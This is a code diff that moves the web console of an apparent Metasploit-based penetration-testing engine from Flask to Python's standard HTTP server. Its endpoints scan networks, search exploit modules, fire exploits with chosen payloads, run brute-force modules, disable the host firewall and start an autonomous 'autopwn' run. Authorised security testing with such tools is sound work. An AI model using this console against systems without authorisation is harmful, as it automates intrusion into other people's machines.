@@ -16,9 +16,15 @@
 #             checks, drive interactive sessions, and launch the autonomous
 #             autopwn pipeline, all from a laptop or tablet over HTTP.
 #
-#             This is a pure add-on: it imports and reuses state.py, scanner.py,
-#             msf.py, system.py, and orchestrator.py unchanged. Live updates are
-#             pushed to the browser with Server-Sent Events (no websocket
+#             Pure add-on and ZERO extra dependencies: it imports and reuses
+#             state.py, scanner.py, msf.py, system.py, and orchestrator.py
+#             unchanged, and the HTTP layer is the Python standard library
+#             (http.server), so it runs in the engine's existing venv with
+#             nothing to install. The runtime bootstrap re-execs into that venv
+#             exactly like orchestrator.py, gated only on the engine runtime
+#             (rich, pymetasploit3), so `python3 webgui.py` just works.
+#
+#             Live updates are pushed with Server-Sent Events (no websocket
 #             dependency); commands are ordinary POSTs. The server binds
 #             127.0.0.1 by default (reach it with an SSH port-forward); bind a
 #             routable address with --host and it is gated by a bearer token.
@@ -34,17 +40,16 @@
 #             misuse arising from its operation.
 # =============================================================================
 """
-webgui.py - Flask control console for the Latchkey engine.
+webgui.py - standard-library HTTP control console for the Latchkey engine.
 
 The console is a thin, stateful adapter. It holds one AppState: the connected
 MsfClient and Scanner, a shared FirewallManager and the msfrpcd lifecycle, the
 current RunState (the single model the UI renders), a small job registry for
 long-running actions, and the set of Server-Sent-Events subscribers. Every
 mutation the UI makes goes through the same engine APIs the orchestrator uses,
-so the manual path and the autopwn path produce identical findings in one
-RunState.
+so the manual path and the autopwn path produce findings in one RunState.
 
-Threading: Flask runs threaded, so each request is its own thread. Long actions
+Threading: ThreadingHTTPServer gives each request its own thread. Long actions
 (scan, fire, brute, aux, autopwn) run on background threads and report progress
 through the activity feed; the browser re-reads state on each feed tick. msfrpcd
 RPC calls are independent HTTP posts and safe to overlap, exactly as they do in
@@ -55,10 +60,13 @@ per-session lock so two reads never interleave.
 from __future__ import annotations
 
 # =============================================================================
-# Runtime venv bootstrap. Mirrors orchestrator.py so `sudo python3 webgui.py`
-# just works: the engine runtime (rich, pymetasploit3) plus flask live in the
-# same root-owned venv, and we re-exec under it on first run. The orchestrator's
-# own bootstrap sentinel is set here before it is ever imported, so importing
+# Runtime venv bootstrap. Identical in spirit to orchestrator.py: the engine
+# runtime (rich, pymetasploit3) lives in a root-owned venv, and we re-exec under
+# it so `sudo python3 webgui.py` (or even a plain `python3 webgui.py` once the
+# venv exists) runs with the right interpreter. The web console adds NO new
+# dependency - it serves from the standard library - so the venv the orchestrator
+# already built is sufficient and nothing new is installed. The orchestrator's
+# bootstrap sentinel is set here before it is ever imported, so importing
 # orchestrator later never re-triggers a bootstrap or a re-exec.
 # =============================================================================
 import os
@@ -66,7 +74,7 @@ import subprocess
 import sys
 
 DEFAULT_VENV_DIR = "/opt/va-pt-venv"
-RUNTIME_DEPS = ("rich", "pymetasploit3", "flask")
+RUNTIME_DEPS = ("rich", "pymetasploit3")
 _REEXEC_SENTINEL = "VAPT_RUNTIME_BOOTSTRAPPED"
 
 
@@ -124,6 +132,10 @@ def _build_venv(venv_dir, venv_python, deps):
 
 
 def _bootstrap_runtime():
+    """Re-exec under the engine venv by default. If the venv exists and can
+    import the engine runtime, hand off to it (this is the common path, and it
+    needs no root). Only an absent or broken venv triggers a build, which needs
+    root once."""
     argv = sys.argv[1:]
     if "-h" in argv or "--help" in argv or "--no-venv" in argv:
         os.environ.setdefault(_REEXEC_SENTINEL, "1")
@@ -138,8 +150,8 @@ def _bootstrap_runtime():
     if not _venv_ready(venv_python, RUNTIME_DEPS):
         if not (hasattr(os, "geteuid") and os.geteuid() == 0):
             _boot_fatal(
-                f"runtime venv at {venv_dir} is not built with {', '.join(RUNTIME_DEPS)}; "
-                "re-run with sudo to create it (one time), or pass --no-venv if those "
+                f"runtime venv at {venv_dir} is not built; re-run with sudo to "
+                f"create it (one time), or pass --no-venv if {', '.join(RUNTIME_DEPS)} "
                 "are already importable by this interpreter")
         _build_venv(venv_dir, venv_python, RUNTIME_DEPS)
     os.environ[_REEXEC_SENTINEL] = "1"
@@ -157,21 +169,19 @@ import argparse
 import json
 import logging
 import queue
+import re
 import secrets
 import threading
 import time
-from functools import wraps
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+from urllib.parse import urlparse, parse_qs, unquote
 
-from flask import (Flask, Response, abort, jsonify, make_response, request,
-                   send_from_directory)
-
-from state import (RunState, HostState, Host, Candidate, Service,
-                   TERMINAL_STATES, TOOL, VERSION)
+from state import (RunState, HostState, Candidate, TERMINAL_STATES, TOOL, VERSION)
 from scanner import Scanner, ScanConfig, NmapError
 from msf import (MsfClient, MsfConfig, MsfUnavailable, RANK_VALUES,
                  login_module_for, _strip_type, _select_payloads, _lhost_for,
                  BRUTE_USER_SEED, BRUTE_PASS_SEED, locate_wordlist,
-                 write_builtin_wordlists)
+                 write_builtin_wordlists, _shell_read)
 from system import (FirewallManager, MsfdManager, find_msfrpcd, resolve_run_as,
                     PreflightError)
 
@@ -179,6 +189,10 @@ logger = logging.getLogger("latchkey.web")
 
 WEB_DIR = os.path.join(os.path.dirname(os.path.abspath(__file__)), "web")
 CONFIG_FILE = ".orchestration_config"
+_STATIC_TYPES = {".html": "text/html; charset=utf-8",
+                 ".js": "text/javascript; charset=utf-8",
+                 ".css": "text/css; charset=utf-8",
+                 ".svg": "image/svg+xml", ".ico": "image/x-icon"}
 
 
 # ===========================================================================
@@ -268,8 +282,6 @@ def stats_dict(s):
 # ===========================================================================
 
 class Job:
-    """One long-running action (scan, fire, brute, aux, autopwn). Rendered in the
-    Jobs panel and the activity feed; carries a terminal result the UI reads."""
     _seq = 0
     _seq_lock = threading.Lock()
 
@@ -279,7 +291,7 @@ class Job:
             self.id = Job._seq
         self.kind = kind
         self.label = label
-        self.state = "running"          # running | done | error
+        self.state = "running"
         self.detail = ""
         self.started = time.time()
         self.finished = 0.0
@@ -310,7 +322,6 @@ class AppState:
         self._sub_lock = threading.Lock()
         self._session_locks: dict[str, threading.Lock] = {}
         self._sl_lock = threading.Lock()
-        # autopwn
         self.autopwn_orch = None
         self.autopwn_thread = None
         self._wordlists = None
@@ -328,9 +339,6 @@ class AppState:
                 pass
 
     def on_activity(self, source, text):
-        """Callback handed to Scanner and MsfClient. Mirrors the TUI feed into
-        both the shared RunState (so autopwn and manual share one history) and
-        the SSE stream."""
         try:
             self.run.record_activity(source, text)
         except Exception:
@@ -349,7 +357,6 @@ class AppState:
                 self._subscribers.remove(q)
 
     def tick(self):
-        """Nudge every SSE client to re-read state."""
         with self._sub_lock:
             subs = list(self._subscribers)
         for q in subs:
@@ -393,8 +400,6 @@ class AppState:
     # -- engine lifecycle --
 
     def connect_engine(self):
-        """Ensure msfrpcd is up (autostart unless disabled) and connect the shared
-        MsfClient. Idempotent. Returns (ok, message)."""
         with self.lock:
             if self.connected and self.msf is not None:
                 return True, "already connected"
@@ -402,8 +407,7 @@ class AppState:
             cfgfile_pw = _read_config_password()
             if not self.mcfg.password:
                 self.mcfg.password = cfgfile_pw or (
-                    _ensure_config_password() if not a.no_msf_autostart
-                    else "")
+                    _ensure_config_password() if not a.no_msf_autostart else "")
             msfrpcd_path = a.msfrpcd_path
             run_as = None
             if not a.no_msf_autostart:
@@ -461,8 +465,7 @@ class AppState:
             "engine_error": self.engine_error,
             "msf": {"host": self.mcfg.host, "port": self.mcfg.port,
                     "live_sessions": sessions},
-            "firewall": fw,
-            "msfd": msfd,
+            "firewall": fw, "msfd": msfd,
             "autopwn_running": autopwn,
             "stats": stats_dict(self.run.stats()),
         }
@@ -472,14 +475,12 @@ class AppState:
             return self._wordlists
         u = locate_wordlist(BRUTE_USER_SEED)
         p = locate_wordlist(BRUTE_PASS_SEED)
-        if u and p:
-            self._wordlists = (u, p)
-        else:
-            self._wordlists = write_builtin_wordlists()
+        self._wordlists = (u, p) if (u and p) else write_builtin_wordlists()
         return self._wordlists
 
 
 APP = None   # set in main()
+_TOKEN = ""
 
 
 # ===========================================================================
@@ -500,7 +501,6 @@ def _ensure_config_password():
     if pw:
         return pw
     pw = secrets.token_urlsafe(32)
-    data = {}
     try:
         with open(CONFIG_FILE) as f:
             data = json.load(f)
@@ -522,194 +522,332 @@ def _ensure_config_password():
 
 
 # ===========================================================================
-# Flask app + token auth.
+# Minimal stdlib HTTP framework: a route table, a Req wrapper, and response
+# helpers. Handlers return ("json", status, obj), ("text", status, body, ctype),
+# or ("sse",) / ("raw",) after writing the response themselves.
 # ===========================================================================
 
-app = Flask(__name__, static_folder=None)
-_TOKEN = ""
+_ROUTES = []   # (method, compiled_regex, fn)
 
 
-def _check_token():
+def route(method, pattern):
+    rx = re.compile("^" + pattern + "$")
+
+    def deco(fn):
+        _ROUTES.append((method, rx, fn))
+        return fn
+    return deco
+
+
+class Req:
+    def __init__(self, handler, method, path, query, body, cookies):
+        self.h = handler
+        self.method = method
+        self.path = path
+        self.query = query
+        self._body = body
+        self.cookies = cookies
+
+    def json(self):
+        if not self._body:
+            return {}
+        try:
+            return json.loads(self._body.decode("utf-8"))
+        except Exception:
+            return {}
+
+    def arg(self, key, default=None):
+        v = self.query.get(key)
+        return v[0] if v else default
+
+
+def _check_token(req):
     if not _TOKEN:
         return True
-    tok = (request.headers.get("X-Latchkey-Token")
-           or request.cookies.get("lk_token")
-           or request.args.get("token"))
+    tok = (req.h.headers.get("X-Latchkey-Token")
+           or req.cookies.get("lk_token")
+           or req.arg("token"))
     return tok == _TOKEN
 
 
-def require_token(fn):
-    @wraps(fn)
-    def wrap(*a, **k):
-        if not _check_token():
-            abort(401)
-        return fn(*a, **k)
-    return wrap
+def JSON(obj, status=200):
+    return ("json", status, obj)
 
 
-@app.after_request
-def _nocache(resp):
-    resp.headers["Cache-Control"] = "no-store"
-    return resp
+def TEXT(body, status=200, ctype="text/plain; charset=utf-8"):
+    return ("text", status, body, ctype)
 
 
-@app.route("/")
-def index():
-    if not _check_token():
-        # allow ?token= to set the cookie then redirect to a clean URL
-        tok = request.args.get("token")
+class Handler(BaseHTTPRequestHandler):
+    server_version = "Latchkey/1.0"
+    protocol_version = "HTTP/1.1"
+
+    def log_message(self, fmt, *a):
+        logger.debug("%s - " + fmt, self.address_string(), *a)
+
+    def _parse(self):
+        u = urlparse(self.path)
+        path = unquote(u.path)
+        query = parse_qs(u.query)
+        length = int(self.headers.get("Content-Length") or 0)
+        body = self.rfile.read(length) if length else b""
+        cookies = {}
+        raw = self.headers.get("Cookie", "")
+        for part in raw.split(";"):
+            if "=" in part:
+                k, _, v = part.strip().partition("=")
+                cookies[k] = v
+        return Req(self, self.method_, path, query, body, cookies)
+
+    def _route(self, req):
+        for method, rx, fn in _ROUTES:
+            if method != req.method:
+                continue
+            m = rx.match(req.path)
+            if m:
+                return fn, m.groupdict()
+        return None, None
+
+    def _dispatch(self, method):
+        self.method_ = method
+        try:
+            req = self._parse()
+        except Exception as e:
+            self._write_text(400, f"bad request: {e}")
+            return
+        # token gate: everything except GET / (which handles its own token).
+        if req.path != "/" and not _check_token(req):
+            self._write_text(401, "401 - token required")
+            return
+        fn, params = self._route(req)
+        if fn is None:
+            self._write_text(404, "404 not found")
+            return
+        try:
+            result = fn(req, **params)
+        except Exception as e:
+            logger.exception("handler error %s %s", method, req.path)
+            self._write_json(500, {"error": str(e)})
+            return
+        if result is None:
+            return                       # handler wrote the response itself (SSE/raw)
+        kind = result[0]
+        if kind == "json":
+            self._write_json(result[1], result[2])
+        elif kind == "text":
+            self._write_text(result[1], result[2], result[3])
+
+    def do_GET(self):
+        self._dispatch("GET")
+
+    def do_POST(self):
+        self._dispatch("POST")
+
+    # -- response writers --
+
+    def _write_json(self, status, obj, extra_headers=None):
+        body = json.dumps(obj).encode("utf-8")
+        self.send_response(status)
+        self.send_header("Content-Type", "application/json")
+        self.send_header("Content-Length", str(len(body)))
+        self.send_header("Cache-Control", "no-store")
+        for k, v in (extra_headers or {}).items():
+            self.send_header(k, v)
+        self.end_headers()
+        try:
+            self.wfile.write(body)
+        except (BrokenPipeError, ConnectionResetError):
+            pass
+
+    def _write_text(self, status, body, ctype="text/plain; charset=utf-8",
+                    extra_headers=None):
+        if isinstance(body, str):
+            body = body.encode("utf-8")
+        self.send_response(status)
+        self.send_header("Content-Type", ctype)
+        self.send_header("Content-Length", str(len(body)))
+        self.send_header("Cache-Control", "no-store")
+        for k, v in (extra_headers or {}).items():
+            self.send_header(k, v)
+        self.end_headers()
+        try:
+            self.wfile.write(body)
+        except (BrokenPipeError, ConnectionResetError):
+            pass
+
+
+# ===========================================================================
+# Routes - static + UI
+# ===========================================================================
+
+@route("GET", r"/")
+def r_index(req):
+    ok = _check_token(req)
+    set_cookie = None
+    if not ok:
+        tok = req.arg("token")
         if tok and tok == _TOKEN:
-            resp = make_response(send_from_directory(WEB_DIR, "index.html"))
-            resp.set_cookie("lk_token", tok, httponly=True, samesite="Lax")
-            return resp
-        return Response("401 - token required. Open the URL printed at startup "
-                        "(it carries ?token=...).", status=401,
-                        mimetype="text/plain")
-    return send_from_directory(WEB_DIR, "index.html")
+            ok = True
+            set_cookie = f"lk_token={tok}; HttpOnly; SameSite=Lax; Path=/"
+        else:
+            return TEXT("401 - token required. Open the URL printed at startup "
+                        "(it carries ?token=...).", 401)
+    try:
+        with open(os.path.join(WEB_DIR, "index.html"), "rb") as f:
+            body = f.read()
+    except OSError:
+        return TEXT("index.html missing", 500)
+    extra = {"Set-Cookie": set_cookie} if set_cookie else None
+    req.h._write_text(200, body, "text/html; charset=utf-8", extra_headers=extra)
+    return None
 
 
-@app.route("/static/<path:fn>")
-def static_files(fn):
-    return send_from_directory(WEB_DIR, fn)
+@route("GET", r"/static/(?P<fn>[A-Za-z0-9_.\-]+)")
+def r_static(req, fn):
+    path = os.path.join(WEB_DIR, fn)
+    if not os.path.isfile(path) or os.path.dirname(os.path.abspath(path)) != WEB_DIR:
+        return TEXT("not found", 404)
+    ext = os.path.splitext(fn)[1].lower()
+    try:
+        with open(path, "rb") as f:
+            body = f.read()
+    except OSError:
+        return TEXT("not found", 404)
+    return TEXT(body, 200, _STATIC_TYPES.get(ext, "application/octet-stream"))
 
 
-# -- read endpoints ---------------------------------------------------------
+# ===========================================================================
+# Routes - read
+# ===========================================================================
 
-@app.route("/api/status")
-@require_token
-def api_status():
-    return jsonify(APP.status_dict())
+@route("GET", r"/api/status")
+def r_status(req):
+    return JSON(APP.status_dict())
 
 
-@app.route("/api/hosts")
-@require_token
-def api_hosts():
+@route("GET", r"/api/hosts")
+def r_hosts(req):
     hosts = [host_dict(h) for h in APP.run.snapshot_hosts()]
     hosts.sort(key=lambda h: _ip_sort_key(h["ip"]))
-    return jsonify({"hosts": hosts, "stats": stats_dict(APP.run.stats())})
+    return JSON({"hosts": hosts, "stats": stats_dict(APP.run.stats())})
 
 
-@app.route("/api/jobs")
-@require_token
-def api_jobs():
-    return jsonify({"jobs": APP.jobs_list()})
+@route("GET", r"/api/jobs")
+def r_jobs(req):
+    return JSON({"jobs": APP.jobs_list()})
 
 
-@app.route("/api/activity")
-@require_token
-def api_activity():
+@route("GET", r"/api/activity")
+def r_activity(req):
     items = [{"ts": a.ts, "source": a.source, "text": a.text}
              for a in APP.run.recent_activity(200)]
-    return jsonify({"activity": items})
+    return JSON({"activity": items})
 
 
-@app.route("/api/stream")
-@require_token
-def api_stream():
+@route("GET", r"/api/stream")
+def r_stream(req):
     q = APP.subscribe()
-
-    def gen():
-        # prime with a tick so the client refreshes immediately
-        yield _sse("tick", {"ts": time.time()})
-        try:
-            while True:
-                try:
-                    kind, data = q.get(timeout=15)
-                    yield _sse(kind, data)
-                except queue.Empty:
-                    yield _sse("ping", {"ts": time.time()})
-        except GeneratorExit:
-            pass
-        finally:
-            APP.unsubscribe(q)
-
-    return Response(gen(), mimetype="text/event-stream",
-                    headers={"Cache-Control": "no-cache",
-                             "X-Accel-Buffering": "no"})
-
-
-def _sse(event, data):
-    return f"event: {event}\ndata: {json.dumps(data)}\n\n"
+    h = req.h
+    try:
+        h.send_response(200)
+        h.send_header("Content-Type", "text/event-stream")
+        h.send_header("Cache-Control", "no-cache")
+        h.send_header("X-Accel-Buffering", "no")
+        h.send_header("Connection", "keep-alive")
+        h.end_headers()
+        _sse_write(h, "tick", {"ts": time.time()})
+        while True:
+            try:
+                kind, data = q.get(timeout=15)
+                _sse_write(h, kind, data)
+            except queue.Empty:
+                _sse_write(h, "ping", {"ts": time.time()})
+    except (BrokenPipeError, ConnectionResetError, OSError):
+        pass
+    finally:
+        APP.unsubscribe(q)
+    return None
 
 
-# -- engine lifecycle -------------------------------------------------------
+def _sse_write(h, event, data):
+    chunk = f"event: {event}\ndata: {json.dumps(data)}\n\n".encode("utf-8")
+    h.wfile.write(chunk)
+    h.wfile.flush()
 
-@app.route("/api/engine/connect", methods=["POST"])
-@require_token
-def api_engine_connect():
+
+# ===========================================================================
+# Routes - engine lifecycle
+# ===========================================================================
+
+@route("POST", r"/api/engine/connect")
+def r_engine_connect(req):
     ok, msg = APP.connect_engine()
     APP.tick()
-    return jsonify({"ok": ok, "message": msg, "status": APP.status_dict()})
+    return JSON({"ok": ok, "message": msg, "status": APP.status_dict()})
 
 
-@app.route("/api/firewall/<action>", methods=["POST"])
-@require_token
-def api_firewall(action):
+@route("POST", r"/api/firewall/(?P<action>[a-z]+)")
+def r_firewall(req, action):
     if action == "disable":
         try:
             backend = APP.fw.disable()
             APP.on_activity("phase", f"firewall disabled ({backend.value})")
         except Exception as e:
-            return jsonify({"ok": False, "message": str(e)}), 500
+            return JSON({"ok": False, "message": str(e)}, 500)
     elif action == "restore":
         try:
             APP.fw.restore()
             APP.on_activity("phase", "firewall restored")
         except Exception as e:
-            return jsonify({"ok": False, "message": str(e)}), 500
+            return JSON({"ok": False, "message": str(e)}, 500)
     else:
-        abort(404)
+        return JSON({"error": "unknown action"}, 404)
     APP.tick()
-    return jsonify({"ok": True, "firewall": APP.fw.status()})
+    return JSON({"ok": True, "firewall": APP.fw.status()})
 
 
-# -- module search / info ---------------------------------------------------
+# ===========================================================================
+# Routes - module search / info
+# ===========================================================================
 
-@app.route("/api/modules/search")
-@require_token
-def api_modules_search():
+@route("GET", r"/api/modules/search")
+def r_mod_search(req):
     if not _engine_ready():
-        return jsonify({"error": "engine not connected"}), 409
-    term = (request.args.get("q") or "").strip()
+        return JSON({"error": "engine not connected"}, 409)
+    term = (req.arg("q") or "").strip()
     if not term:
-        return jsonify({"results": []})
+        return JSON({"results": []})
     try:
         res = APP.msf._client.modules.search(term) or []
     except Exception as e:
-        return jsonify({"error": f"search failed: {e}"}), 500
+        return JSON({"error": f"search failed: {e}"}, 500)
     out = []
     for e in res:
         out.append({
-            "type": e.get("type", ""),
-            "fullname": e.get("fullname", ""),
-            "name": e.get("name", ""),
-            "rank": e.get("rank", ""),
-            "disclosure": e.get("disclosure_date", "")
-                          or e.get("disclosuredate", ""),
+            "type": e.get("type", ""), "fullname": e.get("fullname", ""),
+            "name": e.get("name", ""), "rank": e.get("rank", ""),
+            "disclosure": e.get("disclosure_date", "") or e.get("disclosuredate", ""),
             "cve": _entry_cves(e),
         })
-    # exploits first, then auxiliary, then everything else; rank desc within
     order = {"exploit": 0, "auxiliary": 1, "post": 2, "payload": 3}
     out.sort(key=lambda m: (order.get(m["type"], 9), -_rank_num(m["rank"]),
                             m["fullname"]))
-    return jsonify({"results": out[:400], "count": len(out)})
+    return JSON({"results": out[:400], "count": len(out)})
 
 
-@app.route("/api/module/info")
-@require_token
-def api_module_info():
+@route("GET", r"/api/module/info")
+def r_mod_info(req):
     if not _engine_ready():
-        return jsonify({"error": "engine not connected"}), 409
-    full = (request.args.get("fullname") or "").strip()
+        return JSON({"error": "engine not connected"}, 409)
+    full = (req.arg("fullname") or "").strip()
     if not full:
-        return jsonify({"error": "fullname required"}), 400
+        return JSON({"error": "fullname required"}, 400)
     mtype = full.split("/", 1)[0]
     if mtype not in ("exploit", "auxiliary", "post", "payload"):
         mtype = "exploit"
     ref = _strip_type(full)
     cl = APP.msf._client
-    info = {}
-    opts_meta = {}
+    info, opts_meta = {}, {}
     try:
         info = cl.call("module.info", [mtype, ref]) or {}
     except Exception as e:
@@ -724,17 +862,13 @@ def api_module_info():
             if not isinstance(meta, dict):
                 continue
             options.append({
-                "name": name,
-                "required": bool(meta.get("required")),
+                "name": name, "required": bool(meta.get("required")),
                 "advanced": bool(meta.get("advanced")),
-                "default": meta.get("default"),
-                "desc": meta.get("desc", ""),
-                "type": meta.get("type", ""),
-                "enums": meta.get("enums", []),
+                "default": meta.get("default"), "desc": meta.get("desc", ""),
+                "type": meta.get("type", ""), "enums": meta.get("enums", []),
             })
     options.sort(key=lambda o: (not o["required"], o["advanced"], o["name"]))
-    payloads = []
-    targets = {}
+    payloads, targets = [], {}
     if mtype == "exploit":
         try:
             ex = cl.modules.use("exploit", ref)
@@ -744,52 +878,47 @@ def api_module_info():
         raw_t = info.get("targets") if isinstance(info, dict) else None
         if isinstance(raw_t, dict):
             targets = {str(k): v for k, v in raw_t.items()}
-    return jsonify({
+    return JSON({
         "fullname": full, "type": mtype,
         "name": info.get("name", "") if isinstance(info, dict) else "",
         "rank": info.get("rank", "") if isinstance(info, dict) else "",
         "description": (info.get("description", "")
                         if isinstance(info, dict) else "").strip(),
         "references": _info_refs(info),
-        "options": options,
-        "payloads": payloads,
-        "targets": targets,
+        "options": options, "payloads": payloads, "targets": targets,
     })
 
 
-# -- scan -------------------------------------------------------------------
+# ===========================================================================
+# Routes - scan
+# ===========================================================================
 
-@app.route("/api/scan", methods=["POST"])
-@require_token
-def api_scan():
+@route("POST", r"/api/scan")
+def r_scan(req):
     if not _engine_ready():
-        return jsonify({"error": "engine not connected"}), 409
-    body = request.get_json(force=True, silent=True) or {}
+        return JSON({"error": "engine not connected"}, 409)
+    body = req.json()
     scope = (body.get("scope") or "").strip()
     if not scope:
-        return jsonify({"error": "scope required"}), 400
+        return JSON({"error": "scope required"}, 400)
     full_ports = bool(body.get("full_ports", False))
     try:
         targets = _expand_scope(scope)
     except Exception as e:
-        return jsonify({"error": f"bad scope: {e}"}), 400
+        return JSON({"error": f"bad scope: {e}"}, 400)
     if not targets:
-        return jsonify({"error": "scope expanded to no targets"}), 400
+        return JSON({"error": "scope expanded to no targets"}, 400)
     if len(targets) > 4096:
-        return jsonify({"error": f"scope is {len(targets)} hosts; refine to "
-                                 "<=4096 for the manual console"}), 400
+        return JSON({"error": f"scope is {len(targets)} hosts; refine to "
+                              "<=4096 for the manual console"}, 400)
     job = APP.new_job("scan", f"scan {scope} ({len(targets)} host(s))")
-    t = threading.Thread(target=_scan_worker,
-                         args=(job, targets, full_ports), daemon=True)
-    t.start()
-    return jsonify({"ok": True, "job": job.dict(), "targets": len(targets)})
+    threading.Thread(target=_scan_worker, args=(job, targets, full_ports),
+                     daemon=True).start()
+    return JSON({"ok": True, "job": job.dict(), "targets": len(targets)})
 
 
 def _scan_worker(job, targets, full_ports):
-    run = APP.run
-    scanner = APP.scanner
-    msf = APP.msf
-    # preserve the scanner's configured full/selected-port behavior per request
+    run, scanner = APP.run, APP.scanner
     scanner.cfg.full_ports = full_ports
     try:
         for ip in targets:
@@ -809,14 +938,12 @@ def _scan_worker(job, targets, full_ports):
                 if st == HostState.QUEUED:
                     run.transition(ip, HostState.DISCOVERED)
                 live.append(ip)
-            else:
-                if st == HostState.QUEUED:
-                    run.transition(ip, HostState.DOWN)
+            elif st == HostState.QUEUED:
+                run.transition(ip, HostState.DOWN)
         APP.tick()
         run.set_phase("scan")
         for ip in live:
-            st = run.get_state(ip)
-            if st != HostState.DISCOVERED:
+            if run.get_state(ip) != HostState.DISCOVERED:
                 continue
             run.transition(ip, HostState.SCANNING)
             run.set_host_op(ip, f"version/vulners scan of {ip}")
@@ -834,7 +961,6 @@ def _scan_worker(job, targets, full_ports):
             if services:
                 run.set_services(ip, services)
             run.transition(ip, HostState.ANALYZED)
-            # suggest attacks: assemble candidates like the orchestrator does
             _populate_candidates(ip)
             APP.tick()
         APP.finish_job(job, "done", f"{len(live)} live of {len(targets)}")
@@ -847,8 +973,6 @@ def _scan_worker(job, targets, full_ports):
 
 
 def _populate_candidates(ip):
-    """Build the suggested-attack list for a host exactly as the analyze phase
-    does, so the host detail panel shows the same candidates autopwn would fire."""
     host = APP.run.host_copy(ip)
     if host is None:
         return
@@ -863,36 +987,34 @@ def _populate_candidates(ip):
         APP.run.set_candidates(ip, cands)
 
 
-@app.route("/api/host/<ip>/analyze", methods=["POST"])
-@require_token
-def api_host_analyze(ip):
+@route("POST", r"/api/host/(?P<ip>[^/]+)/analyze")
+def r_host_analyze(req, ip):
     if not _engine_ready():
-        return jsonify({"error": "engine not connected"}), 409
+        return JSON({"error": "engine not connected"}, 409)
     if not APP.run.has_host(ip):
-        return jsonify({"error": "unknown host"}), 404
+        return JSON({"error": "unknown host"}, 404)
     job = APP.new_job("analyze", f"find attacks {ip}")
-    t = threading.Thread(target=_analyze_worker, args=(job, ip), daemon=True)
-    t.start()
-    return jsonify({"ok": True, "job": job.dict()})
+
+    def work():
+        try:
+            _populate_candidates(ip)
+            n = len(APP.run.host_copy(ip).candidates)
+            APP.finish_job(job, "done", f"{n} candidate(s)")
+        except Exception as e:
+            APP.finish_job(job, "error", str(e))
+    threading.Thread(target=work, daemon=True).start()
+    return JSON({"ok": True, "job": job.dict()})
 
 
-def _analyze_worker(job, ip):
-    try:
-        _populate_candidates(ip)
-        n = len(APP.run.host_copy(ip).candidates)
-        APP.finish_job(job, "done", f"{n} candidate(s)")
-    except Exception as e:
-        APP.finish_job(job, "error", str(e))
+# ===========================================================================
+# Routes - fire
+# ===========================================================================
 
-
-# -- fire -------------------------------------------------------------------
-
-@app.route("/api/fire", methods=["POST"])
-@require_token
-def api_fire():
+@route("POST", r"/api/fire")
+def r_fire(req):
     if not _engine_ready():
-        return jsonify({"error": "engine not connected"}), 409
-    body = request.get_json(force=True, silent=True) or {}
+        return JSON({"error": "engine not connected"}, 409)
+    body = req.json()
     ip = (body.get("ip") or "").strip()
     module = (body.get("module") or "").strip()
     port = int(body.get("port") or 0)
@@ -900,33 +1022,25 @@ def api_fire():
     options = body.get("options") or {}
     rank = (body.get("rank") or "").strip()
     if not ip or not module:
-        return jsonify({"error": "ip and module required"}), 400
+        return JSON({"error": "ip and module required"}, 400)
     if not APP.run.has_host(ip):
         APP.run.add_host(ip)
     job = APP.new_job("fire", f"fire {module} @ {ip}:{port or '?'}")
-    t = threading.Thread(target=_fire_worker,
-                         args=(job, ip, module, port, payload, options, rank),
-                         daemon=True)
-    t.start()
-    return jsonify({"ok": True, "job": job.dict()})
+    threading.Thread(target=_fire_worker,
+                     args=(job, ip, module, port, payload, options, rank),
+                     daemon=True).start()
+    return JSON({"ok": True, "job": job.dict()})
 
 
 def _fire_worker(job, ip, module, port, payload, options, rank):
-    run = APP.run
-    msf = APP.msf
+    run, msf = APP.run, APP.msf
     try:
-        host = run.host_copy(ip)
-        if host is None:
-            run.add_host(ip)
-            host = run.host_copy(ip)
-        # make sure the module shows up as a candidate on the host
-        if not any(c.module == module and c.port == port
-                   for c in host.candidates):
+        host = run.host_copy(ip) or (run.add_host(ip) or run.host_copy(ip))
+        if not any(c.module == module and c.port == port for c in host.candidates):
             src = "auxiliary" if module.startswith("auxiliary/") else "msf"
             run.add_candidate(ip, Candidate(module=module, port=port, rank=rank,
                                             source=src))
             host = run.host_copy(ip)
-        # move the host into the attacking state if it is somewhere sensible
         _maybe_attacking(ip)
         if module.startswith("auxiliary/"):
             session, status, detail = _run_aux_module(ip, module, port)
@@ -939,11 +1053,11 @@ def _fire_worker(job, ip, module, port, payload, options, rank):
             if session is not None:
                 run.add_session(ip, session)
         run.update_candidate_fire(ip, module, status, detail)
-        if status == "session" or (session is not None):
+        if status == "session" or session is not None:
             _finalize_host(ip)
-        APP.finish_job(job, "done" if status in ("session", "access") else
-                       ("error" if status in ("error",) else "done"),
-                       f"{status}: {detail}")
+        st = "done" if status in ("session", "access") else \
+             ("error" if status == "error" else "done")
+        APP.finish_job(job, st, f"{status}: {detail}")
     except Exception as e:
         logger.exception("fire worker failed")
         APP.finish_job(job, "error", str(e))
@@ -952,23 +1066,21 @@ def _fire_worker(job, ip, module, port, payload, options, rank):
 
 
 def _run_aux_module(ip, module, port):
-    """Run an auxiliary/unauth module and record any proven access."""
     host = APP.run.host_copy(ip)
     svc_name = next((s.name for s in host.services if s.port == port), "")
-    cand = Candidate(module=module, port=port, source="unauth"
-                     if not module.startswith("auxiliary/") else "auxiliary")
+    cand = Candidate(module=module, port=port,
+                     source="auxiliary" if module.startswith("auxiliary/")
+                     else "unauth")
     access, detail = APP.msf.run_auxiliary(cand, ip, port, svc_name)
     for acc in access:
         APP.run.add_access(ip, acc)
-    status = "access" if access else "no_access"
-    return None, status, detail
+    return None, ("access" if access else "no_access"), detail
 
 
 def _manual_fire(host, ip, module, port, payload_name, options):
     """Fire an exploit with a hand-picked payload and/or custom options. Mirrors
     the engine's _fire_once option/LHOST/LPORT handling and reuses the client's
-    LPORT pool and session matcher, but keeps any session it opens (it is a real
-    attack, not a retest). Returns (Session|None, status, detail)."""
+    LPORT pool and session matcher, but keeps any session it opens."""
     msf = APP.msf
     cl = msf._client
     lport = msf._lport_acquire()
@@ -977,18 +1089,13 @@ def _manual_fire(host, ip, module, port, payload_name, options):
     job_id = None
     try:
         exploit = cl.modules.use("exploit", _strip_type(module))
-        # pick payload: explicit choice, else the engine's best reverse pick
-        if payload_name:
-            payloads = [payload_name]
-        else:
-            payloads = _select_payloads(exploit, module, host)
+        payloads = [payload_name] if payload_name else _select_payloads(exploit, module, host)
         if not payloads:
             return None, "blocked", "no compatible payload"
         payload = cl.modules.use("payload", payloads[0])
         lhost = msf.cfg.lhost or _lhost_for(ip)
